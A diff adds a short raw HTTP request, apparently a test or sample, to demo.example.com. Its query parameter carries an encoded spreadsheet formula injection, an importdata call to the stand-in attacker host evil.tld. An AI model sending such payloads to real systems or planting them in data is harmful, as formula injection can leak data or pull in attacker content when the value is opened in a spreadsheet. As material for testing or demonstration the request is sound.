@@ -1,0 +1,4 @@
+GET /a?data=%3Dimportdata(%26quot;http://evil.tld/x.csv%26quot;) HTTP/1.1
+Host: demo.example.com
+Connection: close
+
